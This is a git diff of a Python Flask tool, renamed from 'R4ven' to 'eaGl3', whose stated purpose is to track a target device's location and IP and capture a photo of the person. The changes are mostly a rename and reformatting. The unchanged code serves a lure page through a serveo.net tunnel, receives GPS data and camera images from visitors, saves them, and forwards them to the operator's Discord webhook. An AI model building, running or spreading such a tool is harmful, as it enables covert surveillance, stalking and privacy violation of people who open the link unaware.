@@ -13,8 +13,9 @@ import random
 import re
 
 # Set up logging
-log_file = "r4ven.log"
-logging.basicConfig(filename=log_file, level=logging.INFO, format='%(asctime)s - %(message)s')
+log_file = "eaGl3.log"
+logging.basicConfig(filename=log_file, level=logging.INFO,
+                    format='%(asctime)s - %(message)s')
 
 DISCORD_WEBHOOK_FILE_NAME = "dwebhook.js"
 HTML_FILE_NAME = "index.html"
@@ -22,7 +23,7 @@ HTML_FILE_NAME = "index.html"
 twitter_url = 'https://spyboy.in/twitter'
 discord = 'https://spyboy.in/Discord'
 blog = 'https://spyboy.blog/'
-github = 'https://github.com/spyboy-productions/r4ven'
+github = 'https://github.com/spyboy-productions/eaGl3'
 
 VERSION = '1.1.4'
 
@@ -50,7 +51,7 @@ if sys.stdout.isatty():
    ".'.'."{B}=.=.=.=.-,/   \,-{B}.=.=.=.=".{sc}'.'."
      `~.`.{M}`.`.`.`.`.     .'.'.'.'.'.'{sc}.~`
         `~.`` {M}` `{sc}.`.\   /.'{M}.' ' ''{sc}.~`
-   {G}R4ven{sc}   `=.-~~-._ ) ( _.-~~-.=`
+   {G}eaGl3{sc}   `=.-~~-._ ) ( _.-~~-.=`
                     `\ /`
                      ( )
                       Y
@@ -63,12 +64,15 @@ else:
 app = Flask(__name__)
 
 parser = argparse.ArgumentParser(
-    description="R4VEN - Track device location, and IP address, and capture a photo with device details.",
+    description="eaGl3 - Track device location, and IP address, and capture a photo with device details.",
     usage=f"{sys.argv[0]} [-t target] [-p port]"
 )
-parser.add_argument("-t", "--target", nargs="?", help="the target url to send the captured images to", default="http://localhost:8000/image")
-parser.add_argument("-p", "--port", nargs="?", help="port to listen on", default=8000)
+parser.add_argument("-t", "--target", nargs="?",
+                    help="the target url to send the captured images to", default="http://localhost:8000/image")
+parser.add_argument("-p", "--port", nargs="?",
+                    help="port to listen on", default=8000)
 args = parser.parse_args()
+
 
 def should_exclude_line(line):
     # Add patterns of lines you want to exclude
@@ -77,12 +81,15 @@ def should_exclude_line(line):
     ]
     return any(pattern in line for pattern in exclude_patterns)
 
+
 def start_port_forwarding():
     command = ["ssh", "-R", "80:localhost:8000", "serveo.net"]
-    logging.info("Starting port forwarding with command: %s", " ".join(command))
-    
-    process = subprocess.Popen(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
-    
+    logging.info("Starting port forwarding with command: %s",
+                 " ".join(command))
+
+    process = subprocess.Popen(
+        command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+
     url_printed = False
     for line in process.stdout:
         line = line.strip()
@@ -97,7 +104,7 @@ def start_port_forwarding():
             elif not should_exclude_line(line):
                 logging.info(line)
                 print(line)
-    
+
     for line in process.stderr:
         line = line.strip()
         if line:
@@ -115,9 +122,11 @@ def get_website():
         pass
     return Response(html_data, content_type="text/html")
 
+
 @app.route("/dwebhook.js", methods=["GET"])
 def get_webhook_js():
     return send_from_directory(directory=os.getcwd(), path=DISCORD_WEBHOOK_FILE_NAME)
+
 
 @app.route("/location_update", methods=["POST"])
 def update_location():
@@ -126,12 +135,13 @@ def update_location():
     update_webhook(discord_webhook, data)
     return "OK"
 
+
 @app.route('/image', methods=['POST'])
 def image():
     i = request.files['image']
     f = ('%s.jpeg' % time.strftime("%Y%m%d-%H%M%S"))
     i.save('%s/%s' % (os.getcwd(), f))
-    #print(f"{B}[+] {C}Picture of the target captured and saved")
+    # print(f"{B}[+] {C}Picture of the target captured and saved")
 
     webhook_url = check_and_get_webhook_url(os.getcwd())
     files = {'image': open(f'{os.getcwd()}/{f}', 'rb')}
@@ -139,9 +149,11 @@ def image():
 
     return Response("%s saved and sent to Discord webhook" % f)
 
+
 @app.route('/get_target', methods=['GET'])
 def get_url():
     return args.target
+
 
 def get_user_choice():
     print(f"{B}[~] {C}What would you like to do?{W}\n")
@@ -150,8 +162,10 @@ def get_user_choice():
     print(f"{Y}3. {W}Fetch Target IP Address")
     print(f"{Y}4. {W}All Of It")
     print(f"\n{M}Note: {W}IP address & Device details available in all the options")
-    choice = input(f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
+    choice = input(
+        f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
     return choice
+
 
 def ask_port_forwarding():
     print(f'____________________________________________________________________________\n')
@@ -159,16 +173,17 @@ def ask_port_forwarding():
     print(f"{Y}1. {W}Yes")
     print(f"{Y}2. {W}No, I will use another method")
     print(f"\n{M}Note: {W}In windows {R}Serveo.net{W} might not work, use option 2 and port forward using tool like Ngrok\n or install WSL2 and some linux distro from windows store and then run the tool using their terminal.")
-    choice = input(f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
+    choice = input(
+        f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
     return choice
+
 
 def check_and_get_webhook_url(folder_name):
     file_path = os.path.join(folder_name, DISCORD_WEBHOOK_FILE_NAME)
 
     # Regular expression to match valid Discord webhook URLs
     webhook_regex = re.compile(
-    r'^https://(discord(app)?\.com)/api(/v\d+)?/webhooks/\d+/[A-Za-z0-9_-]+/?$')
-    
+        r'^https://(discord(app)?\.com)/api(/v\d+)?/webhooks/\d+/[A-Za-z0-9_-]+/?$')
 
     def is_valid_webhook(url):
         return webhook_regex.match(url) is not None
@@ -182,7 +197,8 @@ def check_and_get_webhook_url(folder_name):
                     file.write(dwebhook_input)
                 return dwebhook_input
             else:
-                print(f"{R}Invalid webhook. Please enter a valid Discord webhook URL.{W}")
+                print(
+                    f"{R}Invalid webhook. Please enter a valid Discord webhook URL.{W}")
 
     if not os.path.exists(file_path):
         return get_valid_webhook()
@@ -192,7 +208,8 @@ def check_and_get_webhook_url(folder_name):
             if is_valid_webhook(webhook_url):
                 return webhook_url
             else:
-                print(f"{R}Invalid webhook URL found in file. Please enter a valid Discord webhook URL.{W}")
+                print(
+                    f"{R}Invalid webhook URL found in file. Please enter a valid Discord webhook URL.{W}")
                 return get_valid_webhook()
 
 
@@ -202,8 +219,9 @@ def run_flask(folder_name):
     except FileNotFoundError:
         print(f"{R}Error: Folder '{folder_name}' does not exist.{W}")
         sys.exit(1)
-    
+
     app.run(debug=False, host="0.0.0.0", port=args.port)
+
 
 def print_banners():
     """
@@ -221,8 +239,10 @@ def print_banners():
     log_file_path = os.path.abspath(log_file)
     print(f"{B}[+] {Y}Logs are being saved here:{W} {log_file_path}")
 
-    print(f'\n{B}[!] {R}Note:{G}Track info will be sent to your discord webhook {W}')
+    print(
+        f'\n{B}[!] {R}Note:{G}Track info will be sent to your discord webhook {W}')
     print(f'____________________________________________________________________________\n')
+
 
 def main():
     print_banners()
@@ -231,7 +251,7 @@ def main():
     if choice not in ['1', '2', '3', '4']:
         print(f"{R}Invalid choice. Exiting.{W}")
         sys.exit(1)
-    
+
     if choice == '1':
         folder_name = 'gps'
     elif choice == '2':
@@ -251,16 +271,17 @@ def main():
     else:
         print(f'____________________________________________________________________________\n')
         print(f"{R}Warning: {W}Port forwarding is necessary for the application to work on other devices.\n Make sure to set it up using another method."
-           f"{Y}ngrok, cloudflare, localhost.run etc.{W}")
+              f"{Y}ngrok, cloudflare, localhost.run etc.{W}")
         print(f'____________________________________________________________________________\n')
-    
+
     # Start the Flask server
-    #start_message = f"{G}[+] {C}Flask server started!{W}"
+    # start_message = f"{G}[+] {C}Flask server started!{W}"
     start_message = f"{G}[+] {C}Flask server started! Running on {W}http://127.0.0.1:{args.port}/\n {R}Press CTRL+C to quit{W}"
     print(f"\n{start_message}\n")
     logging.info(start_message)
-    
+
     run_flask(folder_name)
+
 
 if __name__ == "__main__":
     main()
